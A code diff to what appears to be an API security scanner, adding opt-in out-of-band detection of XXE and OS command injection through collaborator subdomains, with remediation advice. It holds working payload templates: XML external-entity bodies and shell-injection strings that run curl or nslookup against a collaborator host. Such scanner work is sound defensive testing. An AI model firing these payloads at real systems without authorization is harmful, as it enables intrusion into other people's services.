@@ -184,6 +184,57 @@ JSON_BODY_FIELDS: list[str] = [
     "destination",
 ]
 
+# ---------------------------------------------------------------------------
+# OAST out-of-band injection vectors (XXE, command injection).
+#
+# These reuse the OAST collaborator + marker correlation that confirms blind
+# SSRF: each payload embeds a unique collaborator subdomain, and a later DNS/
+# HTTP interaction on that subdomain proves the vulnerability. They are opt-in
+# (--oast-xxe / --oast-cmdi) because they send XML bodies / shell metacharacters
+# that are more intrusive than plain URL injection.
+# ---------------------------------------------------------------------------
+
+# XXE payload builders. Each takes a collaborator URL and returns an XML body
+# whose parsing triggers an out-of-band fetch of that URL (external general
+# entity, and an external-DTD parameter entity for parsers that only resolve
+# those). ``{url}`` is substituted per payload with a unique subdomain.
+XXE_PAYLOAD_TEMPLATES: list[str] = [
+    # External general entity referenced from the document body.
+    '<?xml version="1.0" encoding="UTF-8"?>\n'
+    '<!DOCTYPE root [<!ENTITY xxe SYSTEM "{url}">]>\n'
+    "<root>&xxe;</root>",
+    # External DTD via a parameter entity (resolved during DTD processing).
+    '<?xml version="1.0" encoding="UTF-8"?>\n'
+    '<!DOCTYPE root [<!ENTITY % ext SYSTEM "{url}"> %ext;]>\n'
+    "<root>oast</root>",
+]
+
+# Command-injection payload builders. ``{host}`` is a bare collaborator host,
+# ``{url}`` is http://<host>. Variants cover common *nix and Windows shells and
+# both separator and substitution contexts.
+CMDI_PAYLOAD_TEMPLATES: list[str] = [
+    ";curl http://{host}/c;",
+    "|curl http://{host}/c",
+    "$(curl http://{host}/c)",
+    "`curl http://{host}/c`",
+    "&nslookup {host}&",
+    ";nslookup {host};",
+]
+
+# Parameter / field names that frequently feed a shell command or hostname.
+CMDI_PARAMS: list[str] = [
+    "cmd",
+    "command",
+    "exec",
+    "ping",
+    "host",
+    "ip",
+    "domain",
+    "name",
+    "query",
+    "target",
+]
+
 # Signatures that indicate cloud metadata or internal-host content was reached.
 INTERNAL_TARGET_SIGNATURES = [
     "ami-id",
@@ -447,7 +498,16 @@ class SSRFTestingModule(OWASPModule):
             )
             return
         self._oast = client
-        self.logger.info("OAST enabled for blind SSRF confirmation", server=client.server)
+        vectors = ["ssrf"]
+        if getattr(self.config, "oast_xxe", False):
+            vectors.append("xxe")
+        if getattr(self.config, "oast_cmdi", False):
+            vectors.append("cmdi")
+        self.logger.info(
+            "OAST enabled for out-of-band confirmation",
+            server=client.server,
+            vectors=",".join(vectors),
+        )
 
     async def _teardown_oast(self) -> None:
         """Deregister and close the OAST collaborator, if any."""
@@ -501,10 +561,39 @@ class SSRFTestingModule(OWASPModule):
 
         if findings:
             self.logger.warning(
-                "Confirmed blind SSRF via OAST out-of-band interactions",
+                "Confirmed out-of-band vulnerabilities via OAST interactions",
                 confirmed=len(findings),
             )
         return findings
+
+    # Per-vector finding metadata: category, OWASP id, and the human phrase
+    # describing what the out-of-band interaction proves.
+    _OAST_VECTOR_META: dict[str, tuple[str, str, str, str]] = {
+        "ssrf": (
+            "SSRF_BLIND_CONFIRMED",
+            "API7",
+            "blind SSRF",
+            "Validate and allow-list all outbound request destinations, block "
+            "access to internal/link-local ranges and cloud metadata endpoints, "
+            "and disable unused URL-fetch features.",
+        ),
+        "xxe": (
+            "XXE_OOB_CONFIRMED",
+            "API8",
+            "out-of-band XXE (external XML entity)",
+            "Disable external entity and DTD processing in the XML parser "
+            "(resolve_entities=False / FEATURE_SECURE_PROCESSING), and reject "
+            "DOCTYPE declarations on untrusted input.",
+        ),
+        "cmdi": (
+            "CMDI_OOB_CONFIRMED",
+            "API8",
+            "out-of-band OS command injection",
+            "Never pass user input to a shell. Use parameterized process APIs "
+            "without a shell, strict allow-list validation, and drop shell "
+            "metacharacters.",
+        ),
+    }
 
     def _make_oast_finding(
         self,
@@ -512,23 +601,26 @@ class SSRFTestingModule(OWASPModule):
         protocols: "set[str]",
         interaction: OASTInteraction,
     ) -> Finding:
-        """Build an ``SSRF_BLIND_CONFIRMED`` finding from a correlated hit."""
+        """Build a confirmed out-of-band finding from a correlated interaction.
+
+        The finding category/severity is selected by the payload's ``vector``
+        tag (blind SSRF, OOB XXE, or OOB command injection).
+        """
         endpoint_url = str(tag.get("endpoint", ""))
         method = str(tag.get("method", "GET"))
+        vector = str(tag.get("vector", "ssrf"))
         injection_type = str(tag.get("injection_type", "unknown"))
         param = str(tag.get("param", ""))
         proto_list = ", ".join(sorted(p for p in protocols if p)) or "dns"
         remote = interaction.remote_address or "unknown"
-        recommendation = (
-            "Confirmed blind SSRF: the target performed an out-of-band request to "
-            "an attacker-controlled host. Validate and allow-list all outbound "
-            "request destinations, block access to internal/link-local ranges and "
-            "cloud metadata endpoints, and disable unused URL-fetch features."
+
+        category, owasp_category, phrase, recommendation = self._OAST_VECTOR_META.get(
+            vector, self._OAST_VECTOR_META["ssrf"]
         )
         return self._new_finding(
             id="",
-            category="SSRF_BLIND_CONFIRMED",
-            owasp_category="API7",
+            category=category,
+            owasp_category=owasp_category,
             severity=Severity.CRITICAL,
             endpoint=endpoint_url,
             method=method,
@@ -536,37 +628,54 @@ class SSRFTestingModule(OWASPModule):
             response_size=0,
             response_time=0.0,
             evidence=(
-                f"Confirmed blind SSRF via {injection_type} injection into "
+                f"Confirmed {phrase} via {injection_type} injection into "
                 f"'{param}'. The server initiated an out-of-band {proto_list} "
                 f"interaction to the unique collaborator subdomain "
                 f"'{interaction.unique_id}' (source {remote}). This proves the "
-                f"target fetched/resolved an attacker-controlled URL."
+                f"payload executed out-of-band on the target."
             ),
             recommendation=recommendation,
-            payload=f"{injection_type}[{param}]=http://{interaction.unique_id}.<oast>",
+            payload=f"{vector}:{injection_type}[{param}] -> {interaction.unique_id}.<oast>",
+        )
+
+    def _mint_oast_host(
+        self, endpoint_url: str, method: str, vector: str, injection_type: str, param: str
+    ) -> str:
+        """Mint a unique collaborator subdomain tagged with its injection context."""
+        assert self._oast is not None
+        return self._oast.new_payload(
+            {
+                "endpoint": endpoint_url,
+                "method": method,
+                "vector": vector,
+                "injection_type": injection_type,
+                "param": param,
+            }
         )
 
     async def _inject_oast_payloads(self, endpoint_url: str, method: str) -> None:
-        """Inject unique OAST subdomains into every SSRF injection point.
+        """Inject unique OAST subdomains for every enabled out-of-band vector.
 
         No findings are produced here — out-of-band hits are collected later by
         :meth:`_correlate_oast`. Each injection point gets its own unique
-        subdomain so a later interaction pinpoints exactly which parameter
-        carried the SSRF payload.
+        subdomain so a later interaction pinpoints exactly which payload fired.
+
+        Always runs the blind-SSRF vector; XXE and command-injection vectors are
+        opt-in via ``config.oast_xxe`` / ``config.oast_cmdi``.
         """
         if self._oast is None:
             return
+        await self._inject_oast_ssrf(endpoint_url, method)
+        if getattr(self.config, "oast_xxe", False):
+            await self._inject_oast_xxe(endpoint_url, method)
+        if getattr(self.config, "oast_cmdi", False):
+            await self._inject_oast_cmdi(endpoint_url, method)
 
-        async def _inject(injection_type: str, param: str, **probe_kwargs: Any) -> None:
-            assert self._oast is not None
-            host = self._oast.new_payload(
-                {
-                    "endpoint": endpoint_url,
-                    "method": method,
-                    "injection_type": injection_type,
-                    "param": param,
-                }
-            )
+    async def _inject_oast_ssrf(self, endpoint_url: str, method: str) -> None:
+        """Inject plain collaborator URLs into every SSRF injection point."""
+
+        async def _inject(injection_type: str, param: str) -> None:
+            host = self._mint_oast_host(endpoint_url, method, "ssrf", injection_type, param)
             url = f"http://{host}"
             if injection_type == "query":
                 await self._probe(endpoint_url, method, params={param: url})
@@ -594,6 +703,61 @@ class SSRFTestingModule(OWASPModule):
                     body_fields.append(extra)
             for field_name in body_fields:
                 await _inject("body", field_name)
+
+    async def _inject_oast_xxe(self, endpoint_url: str, method: str) -> None:
+        """Send XML bodies whose external entities fetch a collaborator URL.
+
+        Each XXE payload variant uses its own unique subdomain so a later
+        interaction identifies which variant the target's XML parser resolved.
+        State-changing methods are skipped in safe mode.
+        """
+        probe_method = method.upper() if method.upper() in {"POST", "PUT", "PATCH"} else "POST"
+        if self.safe_mode and probe_method in STATE_CHANGING_METHODS:
+            return
+        for idx, template in enumerate(XXE_PAYLOAD_TEMPLATES):
+            host = self._mint_oast_host(
+                endpoint_url, probe_method, "xxe", "xml-body", f"variant{idx}"
+            )
+            body = template.format(url=f"http://{host}/xxe")
+            await self._probe_raw(
+                endpoint_url,
+                probe_method,
+                data=body,
+                headers={"Content-Type": "application/xml"},
+            )
+
+    async def _inject_oast_cmdi(self, endpoint_url: str, method: str) -> None:
+        """Inject command-injection payloads that call out to a collaborator.
+
+        Payloads go into query params, a User-Agent header, and JSON body fields
+        (on body-carrying methods). Each (param, variant) pair gets a unique
+        subdomain so a later DNS/HTTP hit pinpoints the exact injection point.
+        """
+
+        async def _inject(injection_type: str, param: str) -> None:
+            for vidx, template in enumerate(CMDI_PAYLOAD_TEMPLATES):
+                host = self._mint_oast_host(
+                    endpoint_url, method, "cmdi", injection_type, f"{param}#{vidx}"
+                )
+                payload = template.format(host=host, url=f"http://{host}")
+                if injection_type == "query":
+                    await self._probe(endpoint_url, method, params={param: payload})
+                elif injection_type == "header":
+                    await self._probe(endpoint_url, method, headers={"User-Agent": payload})
+                elif injection_type == "body":
+                    await self._probe(
+                        endpoint_url,
+                        method,
+                        headers={"Content-Type": "application/json"},
+                        json={param: payload},
+                    )
+
+        for param in CMDI_PARAMS:
+            await _inject("query", param)
+        await _inject("header", "User-Agent")
+        if method.upper() in {"POST", "PUT", "PATCH"} and not self.safe_mode:
+            for param in CMDI_PARAMS:
+                await _inject("body", param)
 
     async def _test_endpoint(
         self,
@@ -1888,6 +2052,32 @@ class SSRFTestingModule(OWASPModule):
         except Exception as e:
             self.logger.debug(
                 "SSRF probe request failed", endpoint=endpoint_url, method=method, error=str(e)
+            )
+            return None
+
+    async def _probe_raw(
+        self,
+        endpoint_url: str,
+        method: str,
+        data: str | bytes,
+        headers: dict[str, str] | None = None,
+    ) -> Response | None:
+        """Issue a probe with a raw request body (used for XXE XML payloads).
+
+        Separate from :meth:`_probe` so the common JSON/params/headers path
+        keeps its narrow signature. Exceptions are logged at debug and swallowed.
+        """
+        try:
+            kwargs: dict[str, Any] = {"data": data}
+            if headers:
+                kwargs["headers"] = headers
+            return await self.http_client.request(method, endpoint_url, **kwargs)
+        except Exception as e:
+            self.logger.debug(
+                "SSRF raw probe request failed",
+                endpoint=endpoint_url,
+                method=method,
+                error=str(e),
             )
             return None
 
